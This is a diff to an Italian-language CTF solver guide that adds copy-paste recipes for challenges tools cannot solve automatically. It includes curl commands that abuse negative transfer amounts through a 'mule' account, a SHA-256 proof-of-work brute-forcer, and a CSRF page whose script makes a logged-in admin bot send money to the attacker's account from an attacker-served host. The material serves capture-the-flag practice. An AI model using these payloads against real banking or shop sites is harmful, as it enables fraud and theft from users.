@@ -524,6 +524,53 @@ curl -sk -b "$J" "$U/?page=/flag"
 Se il login non passa, prima prova il **§3 (login bypass)** per entrare,
 poi riusa il jar.
 
+### Classi NON auto-risolvibili (logica importi / PoW / bot OOB)
+
+Qui nessun tool non-IA chiude da solo: il solver automatizza il massimo e stampa
+una ricetta numerata. Passi meccanici copia-incolla.
+
+**Logica importi** (bank/shop/voting): il solver prova negativo/zero/overflow/race.
+Se blocca il bonifico **a te stesso**, registra un 2° conto e mandagli un importo
+**negativo** (spesso accredita il mittente):
+
+```bash
+curl -s -c m.jar "$U/signup" --data-urlencode 'username=mule' --data-urlencode 'password=pw1234'
+curl -s -c m.jar "$U/login"  --data-urlencode 'username=mule' --data-urlencode 'password=pw1234'
+curl -s -b m.jar "$U/sendmoney" --data-urlencode 'to=IL_TUO_UTENTE' --data-urlencode 'amount=-1000' --data-urlencode 'description=x'
+```
+
+**Gate Proof-of-Work**: risolvi `sha256` col prefisso di N hex mostrato dalla pagina
+(nonce che *finisce*/*inizia* col prefisso):
+
+```bash
+PFX=abcde   # <-- il prefisso mostrato (cambia ogni volta)
+python3 -c "import hashlib,itertools
+for n in itertools.count():
+    if hashlib.sha256(str(n).encode()).hexdigest().endswith('$PFX'): print(n); break"
+```
+
+**OOB "un bot (admin) apre il tuo link"**: serve un tuo host raggiungibile dal bot
+**in http** (una pagina `https` che posta verso una challenge `http` è bloccata =
+*mixed content*). La via è la **CSRF**: il bot loggato fa un'azione sensibile verso di te.
+Nel LAB, 3 passi:
+
+```bash
+# 1) pagina CSRF (metti CHALLENGE e il TUO utente; piu' importi: il primo <= saldo passa)
+cat > index.html <<'EOF'
+<script>for (const a of [1000000,100000,10000,1000,100])
+  fetch("http://CHALLENGE/sendmoney",{method:"POST",mode:"no-cors",credentials:"include",
+    headers:{"Content-Type":"application/x-www-form-urlencoded"},
+    body:"to=IL_TUO_UTENTE&amount="+a+"&description=cv"});</script>
+EOF
+# 2) servila in http sul tuo IP di rete
+python3 -m http.server 8000
+# 3) (altro terminale) login + PoW + invio URL, tutto in uno:
+./solver oob 'http://CHALLENGE/' http://TUO_IP_LAN:8000/
+```
+
+Il bot apre il link → ricontrolli il tuo saldo, la flag è lì. Da casa (NAT) serve una
+**VPS** che serva lo stesso `index.html` in http; un tunnel **https** non va.
+
 ### Casi che non sono un singolo paste (procedura breve)
 
 - **Crypto lato client** (chiave/AES nel JS): apri la console (F12) e
@@ -558,7 +605,7 @@ shell: `./solver scenari` (lista) poi `./solver scenari <n>`.
 | 4 | GraphQL | introspection dello schema + dump dei campi |
 | 5 | SQLi blind | estrazione char-by-char (boolean/time) con oracolo da adattare |
 | 6 | Race condition | stessa azione in parallelo (doppio riscatto, voto multiplo) |
-| 7 | CSRF PoC | pagina HTML auto-submit |
+| 7 | CSRF / OOB (bot admin apre il tuo link) | pagina che fa agire il bot verso di te + ricetta lab |
 | 8 | Deserializzazione | placeholder richiesta + guida alla gadget chain |
 
 
